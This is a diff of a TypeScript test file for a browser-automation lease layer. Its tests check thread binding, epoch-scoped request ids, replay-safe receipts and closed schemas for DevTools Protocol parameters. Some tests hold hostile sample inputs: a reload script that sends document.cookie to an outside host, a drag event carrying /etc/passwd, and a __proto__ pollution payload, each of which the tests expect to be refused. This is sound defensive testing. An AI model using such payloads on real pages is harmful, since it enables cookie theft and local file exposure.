@@ -8,7 +8,10 @@ import {
   checkLeaseCall,
   createBoundedQueue,
   createReceiptLedger,
+  checkCdpParams,
   EFFECTING_CDP_METHODS,
+  newAutomationEpoch,
+  toAutomationNavState,
   projectCdpEvent,
   projectCdpResult,
   REQUEST_ID_PATTERN,
@@ -20,6 +23,7 @@ const ref: AgentTabRef = { threadId: "t1", tabId: "tab1", generation: 3 };
 const live: { threadId: string; generation: number; controller: "agent" | "human" | "none"; devtoolsOpen: boolean } = { threadId: "t1", generation: 3, controller: "agent", devtoolsOpen: false };
 const dispatched = (requestId: string) => ({ kind: "dispatched" as const, requestId, ref, at: 1 });
 const SECRET = "hunter2";
+const E = newAutomationEpoch();
 
 test("version 1", () => assert.equal(AUTOMATION_PORT_VERSION, 1));
 
@@ -59,7 +63,7 @@ test("the lease is closed: input, reload, dialogs and geometry only; no content,
     "toString",
   ]) {
     assert.equal(CDP_ALLOWED_METHODS.has(method), false, method);
-    assert.equal(checkLeaseCall({ ref, current: live, leaseLive: true, method })?.reason, "method_not_allowed", method);
+    assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method })?.reason, "method_not_allowed", method);
     assert.equal(projectCdpResult(method, {}), null, method);
   }
   for (const event of ["Runtime.consoleAPICalled", "Runtime.exceptionThrown", "Page.frameNavigated", "Page.screencastFrame", "Network.responseReceived", "constructor"]) {
@@ -107,15 +111,15 @@ test("only own properties are read: inherited or prototype keys never pass", () 
 test("effecting lease methods need a requestId; geometry reads do not", () => {
   for (const method of EFFECTING_CDP_METHODS) {
     assert.ok(CDP_ALLOWED_METHODS.has(method), method);
-    assert.equal(checkLeaseCall({ ref, current: live, leaseLive: true, method })?.reason, "request_id_required", method);
-    assert.equal(checkLeaseCall({ ref, current: live, leaseLive: true, method, requestId: "c:1" }), null, method);
+    assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method })?.reason, "request_id_required", method);
+    assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method, requestId: `${E}.c:1` }), null, method);
   }
-  assert.equal(checkLeaseCall({ ref, current: live, leaseLive: true, method: "DOM.getBoxModel" }), null);
+  assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method: "DOM.getBoxModel" }), null);
 });
 
 test("every call re-checks tab, thread, generation, devtools, lease and controller", () => {
   const reason = (over: Partial<typeof live> | null, leaseLive = true) =>
-    checkLeaseCall({ ref, current: over === null ? null : { ...live, ...over }, leaseLive })?.reason ?? null;
+    checkLeaseCall({ boundThreadId: "t1", ref, current: over === null ? null : { ...live, ...over }, leaseLive })?.reason ?? null;
   assert.equal(reason(null), "tab_closed");
   assert.equal(reason({ threadId: "t2" }), "not_owner");
   assert.equal(reason({ generation: 4 }), "stale_generation");
@@ -123,7 +127,7 @@ test("every call re-checks tab, thread, generation, devtools, lease and controll
   assert.equal(reason({}, false), "lease_lost");
   assert.equal(reason({ controller: "human" }), "user_in_control");
   assert.equal(reason({}), null);
-  const refused = checkLeaseCall({ ref, current: null, leaseLive: true });
+  const refused = checkLeaseCall({ boundThreadId: "t1", ref, current: null, leaseLive: true });
   assert.equal(refused?.nothingSent, true);
 });
 
@@ -143,88 +147,127 @@ test("a full queue delivers one overflow notice and ends the subscription", () =
 });
 
 test("ledger: an unseen id is unknown/not_in_ledger, never nothing-sent; a reserved id answers lost_channel until settled", () => {
-  const ledger = createReceiptLedger(4);
-  assert.deepEqual(ledger.get("c:1"), { kind: "unknown", requestId: "c:1", reason: "not_in_ledger" });
-  assert.deepEqual(ledger.reserve("c:1", "click#1"), { kind: "new" });
-  assert.equal(ledger.get("c:1").kind, "unknown");
-  ledger.settle("c:1", dispatched("c:1"));
-  assert.equal(ledger.get("c:1").kind, "dispatched");
+  const ledger = createReceiptLedger(E, 4);
+  assert.deepEqual(ledger.get(`${E}.c:1`), { kind: "unknown", requestId: `${E}.c:1`, reason: "not_in_ledger" });
+  assert.deepEqual(ledger.reserve(`${E}.c:1`, "click#1"), { kind: "new" });
+  assert.equal(ledger.get(`${E}.c:1`).kind, "unknown");
+  ledger.settle(`${E}.c:1`, dispatched(`${E}.c:1`));
+  assert.equal(ledger.get(`${E}.c:1`).kind, "dispatched");
 });
 
 test("ledger round 2 P1-6: reservation is atomic, ids bind to their operation, receipts are monotonic", () => {
-  const ledger = createReceiptLedger(4);
-  assert.equal(ledger.reserve("c:1", "click#1").kind, "new");
+  const ledger = createReceiptLedger(E, 4);
+  assert.equal(ledger.reserve(`${E}.c:1`, "click#1").kind, "new");
   // A second reserve of the same id while in flight never dispatches.
-  const again = ledger.reserve("c:1", "click#1");
+  const again = ledger.reserve(`${E}.c:1`, "click#1");
   assert.ok(again.kind === "replay" && again.receipt.kind === "unknown");
-  const other = ledger.reserve("c:1", "type#2");
+  const other = ledger.reserve(`${E}.c:1`, "type#2");
   assert.ok(other.kind === "refused" && other.receipt.reason === "request_id_reused");
-  ledger.settle("c:1", dispatched("c:1"));
+  ledger.settle(`${E}.c:1`, dispatched(`${E}.c:1`));
   // A late refusal cannot overwrite the dispatched receipt.
-  const late = ledger.settle("c:1", { kind: "refused", reason: "lease_lost", nothingSent: true, message: "late" });
+  const late = ledger.settle(`${E}.c:1`, { kind: "refused", reason: "lease_lost", nothingSent: true, message: "late" });
   assert.equal(late.kind, "dispatched");
-  assert.equal(ledger.get("c:1").kind, "dispatched");
-  const replay = ledger.reserve("c:1", "click#1");
+  assert.equal(ledger.get(`${E}.c:1`).kind, "dispatched");
+  const replay = ledger.reserve(`${E}.c:1`, "click#1");
   assert.ok(replay.kind === "replay" && replay.receipt.kind === "dispatched");
   const bad = ledger.reserve("no-seq", "x");
   assert.ok(bad.kind === "refused" && bad.receipt.reason === "request_id_required");
-  assert.ok(REQUEST_ID_PATTERN.test("host7:42") && !REQUEST_ID_PATTERN.test("host7"));
+  assert.ok(REQUEST_ID_PATTERN.test(`${E}.host-7:42`) && !REQUEST_ID_PATTERN.test("host7:42"));
 });
 
 test("ledger round 2 P1-6: an evicted id never dispatches again, even after a lost channel", () => {
-  const ledger = createReceiptLedger(2);
+  const ledger = createReceiptLedger(E, 2);
   for (const seq of [1, 2, 3, 4]) {
-    assert.equal(ledger.reserve(`c:${seq}`, `op${seq}`).kind, "new");
-    ledger.settle(`c:${seq}`, dispatched(`c:${seq}`));
+    assert.equal(ledger.reserve(`${E}.c:${seq}`, `op${seq}`).kind, "new");
+    ledger.settle(`${E}.c:${seq}`, dispatched(`${E}.c:${seq}`));
   }
   // c:1 and c:2 were dispatched and evicted: a retry after a lost channel must not dispatch.
   for (const seq of [1, 2]) {
-    const retry = ledger.reserve(`c:${seq}`, `op${seq}`);
+    const retry = ledger.reserve(`${E}.c:${seq}`, `op${seq}`);
     assert.ok(retry.kind === "replay" && retry.receipt.kind === "unknown", JSON.stringify(retry));
   }
   // Another client's ids are unaffected; a new seq dispatches.
-  assert.equal(ledger.reserve("d:1", "op").kind, "new");
-  assert.equal(ledger.reserve("c:5", "op5").kind, "new");
+  assert.equal(ledger.reserve(`${E}.d:1`, "op").kind, "new");
+  assert.equal(ledger.reserve(`${E}.c:5`, "op5").kind, "new");
   // In-flight reservations are never evicted.
-  for (const seq of [6, 7, 8]) { ledger.reserve(`c:${seq}`, "x"); ledger.settle(`c:${seq}`, dispatched(`c:${seq}`)); }
-  assert.equal(ledger.get("c:5").kind, "unknown");
-  const stillFlying = ledger.reserve("c:5", "op5");
+  for (const seq of [6, 7, 8]) { ledger.reserve(`${E}.c:${seq}`, "x"); ledger.settle(`${E}.c:${seq}`, dispatched(`${E}.c:${seq}`)); }
+  assert.equal(ledger.get(`${E}.c:5`).kind, "unknown");
+  const stillFlying = ledger.reserve(`${E}.c:5`, "op5");
   assert.ok(stillFlying.kind === "replay" && stillFlying.receipt.kind === "unknown");
 });
 
 test("round 2 P1-5: a lease call needs controller agent", () => {
-  assert.equal(checkLeaseCall({ ref, current: { ...live, controller: "none" }, leaseLive: true, method: "Page.getLayoutMetrics" })?.reason, "not_in_control");
-  assert.equal(checkLeaseCall({ ref, current: { ...live, controller: "none" }, leaseLive: true, method: "Input.dispatchMouseEvent", requestId: "c:1" })?.reason, "not_in_control");
+  assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: { ...live, controller: "none" }, leaseLive: true, method: "Page.getLayoutMetrics" })?.reason, "not_in_control");
+  assert.equal(checkLeaseCall({ boundThreadId: "t1", ref, current: { ...live, controller: "none" }, leaseLive: true, method: "Input.dispatchMouseEvent", requestId: `${E}.c:1` })?.reason, "not_in_control");
 });
 
 test("round 3 P1-6: openAgentTab is bound to thread and URL, answers unknown while opening, replays its tab, survives eviction", () => {
-  const ledger = createReceiptLedger(1);
-  assert.equal(ledger.reserveOpen("c:1", "t1|https://a").kind, "new");
-  const concurrent = ledger.reserveOpen("c:1", "t1|https://a");
+  const ledger = createReceiptLedger(E, 1);
+  assert.equal(ledger.reserveOpen(`${E}.c:1`, "t1|https://a").kind, "new");
+  const concurrent = ledger.reserveOpen(`${E}.c:1`, "t1|https://a");
   assert.ok(concurrent.kind === "unknown", JSON.stringify(concurrent));
-  const changed = ledger.reserveOpen("c:1", "t1|https://evil");
+  const changed = ledger.reserveOpen(`${E}.c:1`, "t1|https://evil");
   assert.ok(changed.kind === "refused" && changed.receipt.reason === "request_id_reused");
-  ledger.settleOpen("c:1", ref);
-  for (const seq of [2, 3, 4]) { ledger.reserve(`c:${seq}`, "x"); ledger.settle(`c:${seq}`, dispatched(`c:${seq}`)); }
-  const replay = ledger.reserveOpen("c:1", "t1|https://a");
+  ledger.settleOpen(`${E}.c:1`, ref);
+  for (const seq of [2, 3, 4]) { ledger.reserve(`${E}.c:${seq}`, "x"); ledger.settle(`${E}.c:${seq}`, dispatched(`${E}.c:${seq}`)); }
+  const replay = ledger.reserveOpen(`${E}.c:1`, "t1|https://a");
   assert.ok(replay.kind === "tab" && replay.ref.tabId === ref.tabId, JSON.stringify(replay));
-  const reuseAfterEviction = ledger.reserveOpen("c:1", "t2|https://b");
+  const reuseAfterEviction = ledger.reserveOpen(`${E}.c:1`, "t2|https://b");
   assert.ok(reuseAfterEviction.kind === "refused");
   ledger.forgetTab(ref.tabId);
-  assert.equal(ledger.openFor("c:1"), null);
+  assert.equal(ledger.openFor(`${E}.c:1`), null);
   // A spent id never opens a second tab after its tab closed.
-  assert.notEqual(ledger.reserveOpen("c:1", "t1|https://a").kind, "new");
+  assert.notEqual(ledger.reserveOpen(`${E}.c:1`, "t1|https://a").kind, "new");
 });
 
 
 test("close before the open settles keeps no dead tab for replay (review P2 on 31aea68)", () => {
-  const ledger = createReceiptLedger(8);
-  assert.equal(ledger.reserveOpen("c:1", "t1|https://a").kind, "new");
-  ledger.settleOpen("c:1", ref, false);
-  assert.equal(ledger.openFor("c:1"), null);
-  assert.equal(ledger.get("c:1").kind, "dispatched");
-  const again = ledger.reserveOpen("c:1", "t1|https://a");
+  const ledger = createReceiptLedger(E, 8);
+  assert.equal(ledger.reserveOpen(`${E}.c:1`, "t1|https://a").kind, "new");
+  ledger.settleOpen(`${E}.c:1`, ref, false);
+  assert.equal(ledger.openFor(`${E}.c:1`), null);
+  assert.equal(ledger.get(`${E}.c:1`).kind, "dispatched");
+  const again = ledger.reserveOpen(`${E}.c:1`, "t1|https://a");
   assert.equal(again.kind, "unknown", JSON.stringify(again));
-  const changed = ledger.reserveOpen("c:1", "t2|https://b");
+  const changed = ledger.reserveOpen(`${E}.c:1`, "t2|https://b");
   assert.equal(changed.kind, "refused");
+});
+
+test("state events carry no URL or title: the nav state is content-free (review P1-1 on bf6678a)", () => {
+  const nav = toAutomationNavState({ kind: "LoadFailed", url: "https://x/?p=" + SECRET, title: SECRET, code: -105, description: SECRET }, { canGoBack: true, canGoForward: false });
+  assert.deepEqual(nav, { phase: "failed", errorCode: -105, canGoBack: true, canGoForward: false });
+  assert.ok(!JSON.stringify(toAutomationNavState({ kind: "Success", url: "https://a/" + SECRET, title: SECRET }, { canGoBack: false, canGoForward: false })).includes(SECRET));
+});
+
+test("lease parameters have closed schemas: no reload script, no drag files, no objectId (review P1-2 on bf6678a)", () => {
+  assert.equal(checkCdpParams("Page.reload", { ignoreCache: true }), null);
+  assert.equal(checkCdpParams("Page.reload", { scriptToEvaluateOnLoad: "fetch('//x?'+document.cookie)" })?.reason, "params_not_allowed");
+  assert.equal(checkCdpParams("Input.dispatchDragEvent", { type: "drop", x: 1, y: 2, data: { items: [], files: ["/etc/passwd"], dragOperationsMask: 1 } })?.reason, "params_not_allowed");
+  assert.equal(checkCdpParams("Input.dispatchDragEvent", { type: "drop", x: 1, y: 2, data: { items: [{ mimeType: "text/plain", data: "hi" }], dragOperationsMask: 1 } }), null);
+  assert.equal(checkCdpParams("DOM.getBoxModel", { objectId: "1.2.3" })?.reason, "params_not_allowed");
+  assert.equal(checkCdpParams("DOM.getBoxModel", { backendNodeId: 7 }), null);
+  assert.equal(checkCdpParams("Input.dispatchMouseEvent", { type: "mousePressed", x: 1, y: 1, button: "left", clickCount: 1 }), null);
+  assert.equal(checkCdpParams("Input.dispatchMouseEvent", { type: "mousePressed", x: "1", y: 1 })?.reason, "params_not_allowed");
+  assert.equal(checkCdpParams("Input.dispatchMouseEvent", JSON.parse('{"type":"mouseMoved","x":1,"y":1,"__proto__":{"evil":1}}'))?.reason, "params_not_allowed");
+  assert.equal(checkCdpParams("Runtime.evaluate", { expression: "1" })?.reason, "method_not_allowed");
+  for (const method of CDP_ALLOWED_METHODS) assert.equal(checkCdpParams(method, {}), null, method);
+});
+
+test("a port serves only its bound thread: another thread's valid ref is refused (review P1-3 on bf6678a)", () => {
+  const other = { threadId: "t2", tabId: "tab9", generation: 1 };
+  const current = { threadId: "t2", generation: 1, controller: "agent" as const, devtoolsOpen: false };
+  assert.equal(checkLeaseCall({ boundThreadId: "t1", ref: other, current, leaseLive: true })?.reason, "not_owner");
+  assert.equal(checkLeaseCall({ boundThreadId: "t2", ref: other, current, leaseLive: true }), null);
+});
+
+test("after a desktop restart an old request id answers unknown/epoch_changed and never dispatches (review P1-4 on bf6678a)", () => {
+  const before = createReceiptLedger(E, 8);
+  const id = `${E}.host-1:5`;
+  assert.equal(before.reserve(id, "click").kind, "new");
+  before.settle(id, dispatched(id));
+  const after = createReceiptLedger(newAutomationEpoch(), 8);
+  const replay = after.reserve(id, "click");
+  assert.ok(replay.kind === "replay" && replay.receipt.kind === "unknown" && replay.receipt.reason === "epoch_changed", JSON.stringify(replay));
+  const open = after.reserveOpen(id, "https://a");
+  assert.equal(open.kind, "unknown");
 });
